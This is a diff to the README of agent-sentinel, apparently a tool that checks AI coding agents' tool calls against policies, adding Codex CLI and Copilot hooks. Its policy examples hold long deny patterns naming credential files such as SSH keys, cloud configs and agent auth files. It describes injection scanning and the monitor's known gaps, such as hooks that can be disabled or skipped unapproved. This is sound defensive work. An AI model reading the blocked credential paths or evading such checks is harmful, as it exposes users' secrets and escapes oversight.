@@ -26,6 +26,8 @@ Framework mapping (OWASP Top 10 for LLM and Agentic Applications, OWASP MCP Top 
 - [Quick start: protect your MCP client in 5 minutes](#quick-start-protect-your-mcp-client-in-5-minutes)
 - [Set up a client by hand](#set-up-a-client-by-hand)
 - [Claude Code hooks](#claude-code-hooks)
+- [Codex CLI](#codex-cli)
+- [GitHub Copilot](#github-copilot)
 - [Use it as a library](#use-it-as-a-library)
 - [Write a policy](#write-a-policy) and the [policy reference](#policy-reference)
 - [Commands](#commands)
@@ -34,6 +36,8 @@ Framework mapping (OWASP Top 10 for LLM and Agentic Applications, OWASP MCP Top 
 - [Sessions shared across servers](#sessions-shared-across-servers)
 - [Contain or sandbox the server](#contain-or-sandbox-the-server)
 - [Checking how a server is started](#checking-how-a-server-is-started)
+- [Checking a repository's agent files](#checking-a-repositorys-agent-files)
+- [In CI: SARIF and a GitHub Action](#in-ci-sarif-and-a-github-action)
 - [What the proxy does with each MCP message](#what-the-proxy-does-with-each-mcp-message)
 - [The audit log](#the-audit-log)
 - [The secret guard](#the-secret-guard)
@@ -150,6 +154,13 @@ Two are for the [Claude Code hooks](#claude-code-hooks) and use Claude Code's to
 | `claude-code` | Claude Code's own tools. Credential folders stay out of reach. A write to an agent's settings or instruction files is asked about. So is a Bash or PowerShell command that reaches the network, installs packages, writes agent settings or hides what it runs. MCP tools are asked about. Once the agent has read both web content and private files, nothing more may be sent out. |
 | `claude-code-strict` | Like `claude-code`, but it refuses what that template asks about, and also any command that names a credential file or a host that looks like it carries data. WebFetch URLs must be short. After untrusted content, a person is asked before anything is sent out. Medium injection findings are blocked, and results that hold a secret are withheld. |
 
+Two more are for the hooks of other hosts and use those hosts' tool names. Both adapters were written from documentation and have not been run against their host:
+
+| Template | What it allows |
+|---|---|
+| `codex` | For the [Codex CLI](#codex-cli) hooks: Codex's shell tool (`Bash`) and its patch tool (`apply_patch`, every file write), with credential folders kept out of reach. Codex cannot ask a person from a hook, so what `claude-code` asks about is refused here. MCP tools get the default until you add rules for them. |
+| `copilot` | For the [GitHub Copilot](#github-copilot) hooks: Copilot's own tools. `bash` and `powershell` commands are judged as in `claude-code`. The argument names of its other tools are not documented, so every write and every `web_fetch` is asked about, and reads are kept from credential files by text alone. An "ask" is a refusal in the cloud agent and in autopilot mode. MCP tools get the default until you add rules for them. |
+
 Every template with tools that write (`starter`, `strict`, `claude-code`, `claude-code-strict`) refuses, without asking, a write to the code agent-sentinel itself runs from: the `agent_sentinel` package in a `site-packages` or `dist-packages` folder, and the `.pth`, `.start`, `sitecustomize` and `usercustomize` files there, which Python runs at every start. A Bash or PowerShell command that writes there is asked about (`claude-code`) or refused (`claude-code-strict`). Reading them stays allowed, and so do model files called `*.pth` anywhere else. [SECURITY.md](https://github.com/FarooqAzamdogar/agent-sentinel/blob/main/SECURITY.md) says what this does not cover, and [A hardened install](#a-hardened-install) how to cover it.
 
 The proxy templates use the tool names of the official reference servers (filesystem, git, fetch, memory). Your servers may use other names. To see them, run `inspect` (it starts the server, lists its tools and stops it; no tool is called):
@@ -212,12 +223,14 @@ It prints a `.mcp.json` entry and a `claude mcp add --scope user github -- ...` 
 What `wrap` does and does not do:
 
 - It changes only the entries it wraps. Unknown keys, order, spacing and line endings stay as they are.
+- It edits plain JSON only. VS Code lets you write comments and trailing commas in `.vscode/mcp.json`; `doctor` and `clients` read such a file, but `wrap` and `unwrap` do not change it, because an edit could lose or misplace a comment. They say so, change nothing and make no backup. Take the comments out, or print an entry with `--name NAME -- <server command>` and paste it yourself. No other client's file is read with comments.
 - Each wrapped server gets the full paths of the policy, the audit log (`audit.jsonl` in the home folder) and its own pins file (in `pins/` in the home folder), and `--name` with the server's name.
 - Each wrapped server also gets `--session-group` with the client's name (`claude-desktop`, `cursor` ...). The servers of one client then share their flow marks, so a flow rule sees what every one of them delivered. `--session-group NAME` picks another name, and `--no-session-group` leaves it out. See [Sessions shared across servers](#sessions-shared-across-servers).
 - Entries that are already wrapped are left alone, with one exception: an entry wrapped by a version before 0.6 has no `--session-group`, and `wrap` offers to add it. That one option is the whole change, shown in the diff like any other, and `--apply` writes it after a backup. An entry that another launcher or Python starts, or that has no `--name`, is skipped with the reason; unwrap and wrap it again. So is an entry that starts the proxy with a package runner (`uvx`, `uv tool run`, `pipx run`): the line says that it is not protected (see step 5).
 - With `--contain`, each entry also gets `--contain`: the server and the processes it starts end with its proxy. This is cleanup, not isolation. See [Contain or sandbox the server](#contain-or-sandbox-the-server).
 - With `--approve-with BACKEND`, each entry also gets the proxy's `--approve-with`: `dialog`, `elicitation` or `command:PROGRAM`, checked as the proxy checks them. Repeat it to give a fallback; the order is kept. A command's program is written as its full path, and for a project's file (`.mcp.json`, `.vscode/mcp.json`, `.cursor/mcp.json`) one inside the project folder is refused, as `doctor` would call that entry broken. When a way to ask cannot work from this terminal (no display, for a dialog), `wrap` warns and writes it all the same, since the client may start the proxy with another environment. Without the option nothing is written, and the proxies refuse every "ask".
 - An entry that is already wrapped keeps its own way of asking. `wrap` says so when you give it another: unwrap the entry and wrap it again, or add `"--approve-with", "dialog"` to its `args` by hand, before the `--`.
+- With `--allow-method METHOD` and `--allow-extension ID`, each entry also gets the proxy's options of those names, for a server that needs an MCP extension: `wrap --client cursor --policy POLICY --server skills --allow-extension io.modelcontextprotocol/skills --allow-method skills/list`. The values are checked as the proxy checks them (never tasks, at most 32 of each) and written before the `--`. A method the method table already has (`tools/call`, `initialize`) needs no option, and `wrap` refuses it with a line that says so. Each one widens what passes (see [Methods outside the table, and extensions](#methods-outside-the-table-and-extensions)), so name the one server that needs it with `--server`; `doctor` and `clients` show a warning line with the methods and extensions each entry lets through. An entry that is already wrapped keeps what it has, and `wrap` says so when you name others: unwrap it and wrap it again.
 - It does not write the other new proxy options (`--pin-server`, the audit key, the sandbox, the limits). They differ per server, so add them to the entry by hand; `doctor` checks them.
 - Before the diff, it lists each server with a `warning:` line for anything risky in how the server is started, for example:
 
@@ -392,7 +405,7 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
   "deny_args": [
     {
       "arg": "*",
-      "pattern": "(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])\\.(ssh|aws|azure|docker|gnupg|kube|env|netrc|npmrc|pypirc|pgpass|git-credentials)\\b(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|id_(rsa|dsa|ecdsa|ed25519)(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(ssh|aws|azure|docker|gnupg|kube|env|netrc|npmrc|pypirc|pgpass|git-cr|id_ed2)~[0-9](?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(\\.config|config~[0-9]+)(:[^\\\\/\\s]{0,40})?[\\\\/](gh|gcloud|github-copilot)\\b(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|(^|[\\\\/])proc[\\\\/][^\\\\/]+[\\\\/]environ\\b(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|claude_desktop_config\\.json(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])\\.claude\\.json\\b(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])\\.(cursor|vscode)(:[^\\\\/\\s]{0,40})?[\\\\/]mcp\\.json\\b(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|[\\\\/]code(:[^\\\\/\\s]{0,40})?[\\\\/]user(:[^\\\\/\\s]{0,40})?[\\\\/]mcp\\.json\\b(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))"
+      "pattern": "(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])\\.(ssh|aws|azure|docker|gnupg|kube|env|netrc|npmrc|pypirc|pgpass|git-credentials)\\b(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|id_(rsa|dsa|ecdsa|ed25519)(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(ssh|aws|azure|docker|gnupg|kube|env|netrc|npmrc|pypirc|pgpass|git-cr|id_ed2)~[0-9](?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(\\.config|config~[0-9]+)(:[^\\\\/\\s]{0,40})?[\\\\/](gh|gcloud|github-copilot)\\b(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|(^|[\\\\/])proc[\\\\/][^\\\\/]+[\\\\/]environ\\b(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|claude_desktop_config\\.json(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])\\.claude\\.json\\b(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])\\.(cursor|vscode)(:[^\\\\/\\s]{0,40})?[\\\\/]mcp\\.json\\b(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|[\\\\/]code(:[^\\\\/\\s]{0,40})?[\\\\/]user(:[^\\\\/\\s]{0,40})?[\\\\/]mcp\\.json\\b(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])\\.claude(:[^\\\\/\\s]{0,40})?[\\\\/]\\.credentials\\.json\\b(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))|(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])\\.codex(:[^\\\\/\\s]{0,40})?[\\\\/]auth\\.json\\b(?!\\.(example|sample|template|dist)(?=$|[\\s'\\\"`<>|;&,)}\\]\\u2018-\\u201e]))"
     },
     { "arg": "*", "contains": ".agent-sentinel" },
     { "arg": "*", "pattern": "(^|[\\\\/:])agent-~[0-9]" }
@@ -426,13 +439,13 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
         { "arg": "file_path", "type": "path", "roots": ["~/.ssh", "~/.aws", "~/.agent-sentinel"] },
         {
           "arg": "file_path",
-          "pattern": "(^|[\\\\/:])\\.claude(:[^\\\\/\\s]{0,40})?[\\\\/](settings(\\.local)?\\.json|hooks|agents|skills|commands|rules|plugins|dev-mods)\\b|(^|[\\\\/:])\\.mcp\\.json\\b|(^|[\\\\/:])(CLAUDE(\\.local)?|AGENTS|MEMORY|GEMINI)\\.md\\b|(^|[\\\\/:])\\.github(:[^\\\\/\\s]{0,40})?[\\\\/]copilot-instructions\\.md\\b|(^|[\\\\/:])\\.vscode(:[^\\\\/\\s]{0,40})?[\\\\/](settings|tasks|launch)\\.json\\b|(^|[\\\\/:])\\.cursor(:[^\\\\/\\s]{0,40})?[\\\\/](rules|cli\\.json|hooks\\.json)\\b|(^|[\\\\/:])\\.cursorrules\\b|(^|[\\\\/:])\\.(gemini|windsurf)(:[^\\\\/\\s]{0,40})?([\\\\/]|$)|(^|[\\\\/:])mcp_config\\.json\\b|(^|[\\\\/:])\\.codex(:[^\\\\/\\s]{0,40})?[\\\\/]config\\.toml\\b|(^|[\\\\/:])\\.git(:[^\\\\/\\s]{0,40})?[\\\\/](hooks|config)\\b|(^|[\\\\/:])\\.(bashrc|bash_profile|bash_login|zshrc|zshenv|zprofile|profile)\\b|(^|[\\\\/:])([\\w.]+_)?profile\\.ps1\\b",
+          "pattern": "(^|[\\\\/:])\\.claude(:[^\\\\/\\s]{0,40})?[\\\\/](settings(\\.local)?\\.json|hooks|agents|skills|commands|rules|plugins|dev-mods)\\b|(^|[\\\\/:])\\.mcp\\.json\\b|(^|[\\\\/:])(CLAUDE(\\.local)?|AGENTS|MEMORY|GEMINI)\\.md\\b|(^|[\\\\/:])\\.github(:[^\\\\/\\s]{0,40})?[\\\\/](copilot-instructions\\.md|hooks|copilot)\\b|(^|[\\\\/:])\\.copilot(:[^\\\\/\\s]{0,40})?[\\\\/](hooks|settings\\.json|config\\.json)\\b|(^|[\\\\/:])\\.vscode(:[^\\\\/\\s]{0,40})?[\\\\/](settings|tasks|launch)\\.json\\b|(^|[\\\\/:])\\.cursor(:[^\\\\/\\s]{0,40})?[\\\\/](rules|cli\\.json|hooks\\.json)\\b|(^|[\\\\/:])\\.cursorrules\\b|(^|[\\\\/:])\\.(gemini|windsurf)(:[^\\\\/\\s]{0,40})?([\\\\/]|$)|(^|[\\\\/:])mcp_config\\.json\\b|(^|[\\\\/:])\\.codex(:[^\\\\/\\s]{0,40})?[\\\\/](config\\.toml|hooks\\.json|requirements\\.toml)\\b|(^|[\\\\/:])\\.git(:[^\\\\/\\s]{0,40})?[\\\\/](hooks|config)\\b|(^|[\\\\/:])\\.(bashrc|bash_profile|bash_login|zshrc|zshenv|zprofile|profile)\\b|(^|[\\\\/:])([\\w.]+_)?profile\\.ps1\\b",
           "action": "ask"
         },
         {
           "arg": "file_path",
           "type": "path",
-          "roots": ["~/.claude", "~/.cursor", "~/.codeium", "~/.gemini", "~/.codex", "~/.agent-sentinel"],
+          "roots": ["~/.claude", "~/.cursor", "~/.codeium", "~/.gemini", "~/.codex", "~/.copilot", "~/.agent-sentinel"],
           "action": "ask"
         },
         {
@@ -458,13 +471,13 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
         { "arg": "file_path", "type": "path", "roots": ["~/.ssh", "~/.aws", "~/.agent-sentinel"] },
         {
           "arg": "file_path",
-          "pattern": "(^|[\\\\/:])\\.claude(:[^\\\\/\\s]{0,40})?[\\\\/](settings(\\.local)?\\.json|hooks|agents|skills|commands|rules|plugins|dev-mods)\\b|(^|[\\\\/:])\\.mcp\\.json\\b|(^|[\\\\/:])(CLAUDE(\\.local)?|AGENTS|MEMORY|GEMINI)\\.md\\b|(^|[\\\\/:])\\.github(:[^\\\\/\\s]{0,40})?[\\\\/]copilot-instructions\\.md\\b|(^|[\\\\/:])\\.vscode(:[^\\\\/\\s]{0,40})?[\\\\/](settings|tasks|launch)\\.json\\b|(^|[\\\\/:])\\.cursor(:[^\\\\/\\s]{0,40})?[\\\\/](rules|cli\\.json|hooks\\.json)\\b|(^|[\\\\/:])\\.cursorrules\\b|(^|[\\\\/:])\\.(gemini|windsurf)(:[^\\\\/\\s]{0,40})?([\\\\/]|$)|(^|[\\\\/:])mcp_config\\.json\\b|(^|[\\\\/:])\\.codex(:[^\\\\/\\s]{0,40})?[\\\\/]config\\.toml\\b|(^|[\\\\/:])\\.git(:[^\\\\/\\s]{0,40})?[\\\\/](hooks|config)\\b|(^|[\\\\/:])\\.(bashrc|bash_profile|bash_login|zshrc|zshenv|zprofile|profile)\\b|(^|[\\\\/:])([\\w.]+_)?profile\\.ps1\\b",
+          "pattern": "(^|[\\\\/:])\\.claude(:[^\\\\/\\s]{0,40})?[\\\\/](settings(\\.local)?\\.json|hooks|agents|skills|commands|rules|plugins|dev-mods)\\b|(^|[\\\\/:])\\.mcp\\.json\\b|(^|[\\\\/:])(CLAUDE(\\.local)?|AGENTS|MEMORY|GEMINI)\\.md\\b|(^|[\\\\/:])\\.github(:[^\\\\/\\s]{0,40})?[\\\\/](copilot-instructions\\.md|hooks|copilot)\\b|(^|[\\\\/:])\\.copilot(:[^\\\\/\\s]{0,40})?[\\\\/](hooks|settings\\.json|config\\.json)\\b|(^|[\\\\/:])\\.vscode(:[^\\\\/\\s]{0,40})?[\\\\/](settings|tasks|launch)\\.json\\b|(^|[\\\\/:])\\.cursor(:[^\\\\/\\s]{0,40})?[\\\\/](rules|cli\\.json|hooks\\.json)\\b|(^|[\\\\/:])\\.cursorrules\\b|(^|[\\\\/:])\\.(gemini|windsurf)(:[^\\\\/\\s]{0,40})?([\\\\/]|$)|(^|[\\\\/:])mcp_config\\.json\\b|(^|[\\\\/:])\\.codex(:[^\\\\/\\s]{0,40})?[\\\\/](config\\.toml|hooks\\.json|requirements\\.toml)\\b|(^|[\\\\/:])\\.git(:[^\\\\/\\s]{0,40})?[\\\\/](hooks|config)\\b|(^|[\\\\/:])\\.(bashrc|bash_profile|bash_login|zshrc|zshenv|zprofile|profile)\\b|(^|[\\\\/:])([\\w.]+_)?profile\\.ps1\\b",
           "action": "ask"
         },
         {
           "arg": "file_path",
           "type": "path",
-          "roots": ["~/.claude", "~/.cursor", "~/.codeium", "~/.gemini", "~/.codex", "~/.agent-sentinel"],
+          "roots": ["~/.claude", "~/.cursor", "~/.codeium", "~/.gemini", "~/.codex", "~/.copilot", "~/.agent-sentinel"],
           "action": "ask"
         },
         {
@@ -490,13 +503,13 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
         { "arg": "file_path", "type": "path", "roots": ["~/.ssh", "~/.aws", "~/.agent-sentinel"] },
         {
           "arg": "file_path",
-          "pattern": "(^|[\\\\/:])\\.claude(:[^\\\\/\\s]{0,40})?[\\\\/](settings(\\.local)?\\.json|hooks|agents|skills|commands|rules|plugins|dev-mods)\\b|(^|[\\\\/:])\\.mcp\\.json\\b|(^|[\\\\/:])(CLAUDE(\\.local)?|AGENTS|MEMORY|GEMINI)\\.md\\b|(^|[\\\\/:])\\.github(:[^\\\\/\\s]{0,40})?[\\\\/]copilot-instructions\\.md\\b|(^|[\\\\/:])\\.vscode(:[^\\\\/\\s]{0,40})?[\\\\/](settings|tasks|launch)\\.json\\b|(^|[\\\\/:])\\.cursor(:[^\\\\/\\s]{0,40})?[\\\\/](rules|cli\\.json|hooks\\.json)\\b|(^|[\\\\/:])\\.cursorrules\\b|(^|[\\\\/:])\\.(gemini|windsurf)(:[^\\\\/\\s]{0,40})?([\\\\/]|$)|(^|[\\\\/:])mcp_config\\.json\\b|(^|[\\\\/:])\\.codex(:[^\\\\/\\s]{0,40})?[\\\\/]config\\.toml\\b|(^|[\\\\/:])\\.git(:[^\\\\/\\s]{0,40})?[\\\\/](hooks|config)\\b|(^|[\\\\/:])\\.(bashrc|bash_profile|bash_login|zshrc|zshenv|zprofile|profile)\\b|(^|[\\\\/:])([\\w.]+_)?profile\\.ps1\\b",
+          "pattern": "(^|[\\\\/:])\\.claude(:[^\\\\/\\s]{0,40})?[\\\\/](settings(\\.local)?\\.json|hooks|agents|skills|commands|rules|plugins|dev-mods)\\b|(^|[\\\\/:])\\.mcp\\.json\\b|(^|[\\\\/:])(CLAUDE(\\.local)?|AGENTS|MEMORY|GEMINI)\\.md\\b|(^|[\\\\/:])\\.github(:[^\\\\/\\s]{0,40})?[\\\\/](copilot-instructions\\.md|hooks|copilot)\\b|(^|[\\\\/:])\\.copilot(:[^\\\\/\\s]{0,40})?[\\\\/](hooks|settings\\.json|config\\.json)\\b|(^|[\\\\/:])\\.vscode(:[^\\\\/\\s]{0,40})?[\\\\/](settings|tasks|launch)\\.json\\b|(^|[\\\\/:])\\.cursor(:[^\\\\/\\s]{0,40})?[\\\\/](rules|cli\\.json|hooks\\.json)\\b|(^|[\\\\/:])\\.cursorrules\\b|(^|[\\\\/:])\\.(gemini|windsurf)(:[^\\\\/\\s]{0,40})?([\\\\/]|$)|(^|[\\\\/:])mcp_config\\.json\\b|(^|[\\\\/:])\\.codex(:[^\\\\/\\s]{0,40})?[\\\\/](config\\.toml|hooks\\.json|requirements\\.toml)\\b|(^|[\\\\/:])\\.git(:[^\\\\/\\s]{0,40})?[\\\\/](hooks|config)\\b|(^|[\\\\/:])\\.(bashrc|bash_profile|bash_login|zshrc|zshenv|zprofile|profile)\\b|(^|[\\\\/:])([\\w.]+_)?profile\\.ps1\\b",
           "action": "ask"
         },
         {
           "arg": "file_path",
           "type": "path",
-          "roots": ["~/.claude", "~/.cursor", "~/.codeium", "~/.gemini", "~/.codex", "~/.agent-sentinel"],
+          "roots": ["~/.claude", "~/.cursor", "~/.codeium", "~/.gemini", "~/.codex", "~/.copilot", "~/.agent-sentinel"],
           "action": "ask"
         },
         {
@@ -522,13 +535,13 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
         { "arg": "notebook_path", "type": "path", "roots": ["~/.ssh", "~/.aws", "~/.agent-sentinel"] },
         {
           "arg": "notebook_path",
-          "pattern": "(^|[\\\\/:])\\.claude(:[^\\\\/\\s]{0,40})?[\\\\/](settings(\\.local)?\\.json|hooks|agents|skills|commands|rules|plugins|dev-mods)\\b|(^|[\\\\/:])\\.mcp\\.json\\b|(^|[\\\\/:])(CLAUDE(\\.local)?|AGENTS|MEMORY|GEMINI)\\.md\\b|(^|[\\\\/:])\\.github(:[^\\\\/\\s]{0,40})?[\\\\/]copilot-instructions\\.md\\b|(^|[\\\\/:])\\.vscode(:[^\\\\/\\s]{0,40})?[\\\\/](settings|tasks|launch)\\.json\\b|(^|[\\\\/:])\\.cursor(:[^\\\\/\\s]{0,40})?[\\\\/](rules|cli\\.json|hooks\\.json)\\b|(^|[\\\\/:])\\.cursorrules\\b|(^|[\\\\/:])\\.(gemini|windsurf)(:[^\\\\/\\s]{0,40})?([\\\\/]|$)|(^|[\\\\/:])mcp_config\\.json\\b|(^|[\\\\/:])\\.codex(:[^\\\\/\\s]{0,40})?[\\\\/]config\\.toml\\b|(^|[\\\\/:])\\.git(:[^\\\\/\\s]{0,40})?[\\\\/](hooks|config)\\b|(^|[\\\\/:])\\.(bashrc|bash_profile|bash_login|zshrc|zshenv|zprofile|profile)\\b|(^|[\\\\/:])([\\w.]+_)?profile\\.ps1\\b",
+          "pattern": "(^|[\\\\/:])\\.claude(:[^\\\\/\\s]{0,40})?[\\\\/](settings(\\.local)?\\.json|hooks|agents|skills|commands|rules|plugins|dev-mods)\\b|(^|[\\\\/:])\\.mcp\\.json\\b|(^|[\\\\/:])(CLAUDE(\\.local)?|AGENTS|MEMORY|GEMINI)\\.md\\b|(^|[\\\\/:])\\.github(:[^\\\\/\\s]{0,40})?[\\\\/](copilot-instructions\\.md|hooks|copilot)\\b|(^|[\\\\/:])\\.copilot(:[^\\\\/\\s]{0,40})?[\\\\/](hooks|settings\\.json|config\\.json)\\b|(^|[\\\\/:])\\.vscode(:[^\\\\/\\s]{0,40})?[\\\\/](settings|tasks|launch)\\.json\\b|(^|[\\\\/:])\\.cursor(:[^\\\\/\\s]{0,40})?[\\\\/](rules|cli\\.json|hooks\\.json)\\b|(^|[\\\\/:])\\.cursorrules\\b|(^|[\\\\/:])\\.(gemini|windsurf)(:[^\\\\/\\s]{0,40})?([\\\\/]|$)|(^|[\\\\/:])mcp_config\\.json\\b|(^|[\\\\/:])\\.codex(:[^\\\\/\\s]{0,40})?[\\\\/](config\\.toml|hooks\\.json|requirements\\.toml)\\b|(^|[\\\\/:])\\.git(:[^\\\\/\\s]{0,40})?[\\\\/](hooks|config)\\b|(^|[\\\\/:])\\.(bashrc|bash_profile|bash_login|zshrc|zshenv|zprofile|profile)\\b|(^|[\\\\/:])([\\w.]+_)?profile\\.ps1\\b",
           "action": "ask"
         },
         {
           "arg": "notebook_path",
           "type": "path",
-          "roots": ["~/.claude", "~/.cursor", "~/.codeium", "~/.gemini", "~/.codex", "~/.agent-sentinel"],
+          "roots": ["~/.claude", "~/.cursor", "~/.codeium", "~/.gemini", "~/.codex", "~/.copilot", "~/.agent-sentinel"],
           "action": "ask"
         },
         {
@@ -684,7 +697,7 @@ Good to know:
 - `hook install` warns when the policy would let the agent write the settings file it is changing, or when the audit key file is inside the project. It also says what happens if the policy file changes during a session.
 - Each session's flow marks, rate-limit counts, session limits, settings snapshot and the hash of the policy it began with are kept in `hook-state/` in the home folder (`--state-dir` to change it). Since 0.6 it also holds the last 512 characters of the last tool output, with the secrets the guard knows replaced, so that an injection split over two outputs is seen. The folder is made owner-only, and files of sessions not used for 30 days are removed. Keep it out of the agent's reach.
 - Every hook run is a new Python process, so each tool call takes a little longer (about 0.1 to 0.3 seconds).
-- Only Claude Code is supported. Hooks for Codex, Cursor, VS Code (Copilot) and the Antigravity CLI are not built yet.
+- Of the other hosts, Codex CLI and GitHub Copilot have hooks here (see [Codex CLI](#codex-cli) and [GitHub Copilot](#github-copilot)). Hooks for Cursor and the Antigravity CLI are not built yet.
 
 ### A managed install
 
@@ -787,6 +800,167 @@ The `claude-code-strict` template asks before a skill whose name holds a `:` or 
 - **Commands a skill runs while it loads are unchecked before Claude Code v2.1.332**, and a command the policy would ask about is refused there instead: the event shows no prompt.
 - **Some of Claude Code's tools have no rule in the templates** and are refused until you add one: `EnterWorktree`, `ExitWorktree`, `LSP`, `CronCreate`, `CronDelete`, `CronList`, `SendMessage`, `ListAgents`, `REPL`, `Workflow`, `Artifact`, `SendUserFile`, `RemoteTrigger`, `ListSkills`, `SearchSkills` and `WaitForMcpServers`. `hook install` names the ones your policy refuses. The list of tools the templates are checked against is the part of Claude Code's tools reference that was confirmed on 2026-12-02, not all of it.
 - **The hooks run only while Claude Code runs them.** `disableAllHooks` switches them off, and a mod can decide a call before them, unless they are in managed settings. `doctor` says which of these applies to you; see [A managed install](#a-managed-install).
+
+## Codex CLI
+
+This adapter was written from Codex's documentation and its source at version 0.173.0. It has not been run against Codex: its tests send events in the shape those sources describe. Read [the limits](#limits-of-the-codex-adapter) before you rely on it.
+
+OpenAI's Codex CLI has hooks of its own, and agent-sentinel answers three of them:
+
+- **Before every tool call Codex hands its hooks** (PreToolUse), the call is checked against the policy, the secret guard, the flow rules and the limits, as in Claude Code. A refused call gets a generic reason and a reference (`(ref 7f3a9c21)`).
+- **`Bash` is Codex's shell tool.** Its command is read by the command reader (see [Command rules](#command-rules)).
+- **`apply_patch` is every file write and edit.** The hook reads the patch and judges each file it adds, updates, deletes or moves as a write; a move counts for both names. The policy sees the files as the argument `paths`, with full paths. A patch the hook cannot read with certainty is refused, and so is a `Bash` command that carries a patch.
+- **MCP tools** are named `mcp__<server>__<tool>`, as in Claude Code.
+- **After an MCP tool** (PostToolUse), what it returned is scanned. A poisoned result is replaced with a text that says it was withheld. With `injection.warn_severity`, a result that reads like instructions reaches the model with a notice to treat it as data.
+- **When a session starts** (SessionStart), the session's state and the policy file's hash are recorded, as in Claude Code: a session whose policy file changes is refused from then on.
+
+Three things differ from Claude Code:
+
+- **Codex cannot ask a person from a hook.** It runs a call whose hook answers "ask". So a call the policy asks about is refused, and the hook's stderr says why. Use a policy that asks about nothing, such as the `codex` template.
+- **Codex takes no changed copy of a result.** With `secrets.in_results: "redact"`, a result that holds a secret is withheld whole. MCP output is not cleaned of escape codes.
+- **Codex does not say where an MCP server is configured.** A rule with `"sources"` refuses every call here.
+
+### Install the Codex hooks
+
+```
+agent-sentinel init --template codex --out ~/.agent-sentinel/codex-policy.json
+agent-sentinel hook install codex --policy ~/.agent-sentinel/codex-policy.json
+agent-sentinel hook install codex --policy ~/.agent-sentinel/codex-policy.json --settings ~/.codex/hooks.json --apply
+```
+
+The second command prints the hooks and writes nothing. The third merges them into a `hooks.json` after a backup; without `--apply` it shows the change only. Another program's entries in the file are kept, a second install changes nothing, and a file that cannot be read with certainty is refused and left as it is. Then open Codex and approve the entries with `/hooks`: **Codex skips a hook that is not approved, and says nothing.** Any later change to an entry needs a new approval.
+
+- **`hook uninstall codex --settings FILE [--apply]`** takes agent-sentinel's entries out again and leaves the rest. `hook uninstall claude-code --settings FILE [--apply]` does the same for a Claude Code settings file.
+- **`--managed --out FILE`** writes a new file for an administrator to put at `/etc/codex/hooks.json` or `%ProgramData%\OpenAI\Codex\hooks.json`. Hooks there need no approval. agent-sentinel never writes to those folders itself.
+- **`--scan-all-results`** scans what every tool returns, not only MCP tools. `--no-log-args`, `--audit`, `--state-dir` and the other audit options are those of the Claude Code hooks. `--scan-subagent-reports` is refused: Codex has no such event.
+- **The entries** are for SessionStart, PreToolUse and PostToolUse (matcher `^mcp__.*$`). Each runs this Python by its full path with `hook codex` and has a timeout of 60 seconds. The two tool entries carry `"onFailure": "block"`. On Windows each also has `commandWindows`, with every path that holds a space in double quotes; a path that holds `"`, `%` or a line break is refused.
+- **PermissionRequest is answered but not installed.** With both events installed, a call would be counted twice against the session limits. The hook answers it with a denial for a call the policy blocks, and with nothing otherwise; it never approves a call for you.
+- **Audit records** of these calls carry `"server": "codex"`.
+
+### The codex template
+
+`agent-sentinel init --template codex` writes a policy with Codex's tool names. The table of tools it knows is dated 2026-12-03 (`templates.CODEX_DOCUMENTED_TOOLS`) and a test holds the template to it.
+
+| Tool | What the template does |
+|---|---|
+| `Bash` | Allowed. Refused: a command that reaches the network, installs packages, writes agent settings or hides what it runs; a command the reader cannot read; a command that names a credential the baseline protects. The reader reads it as bash. |
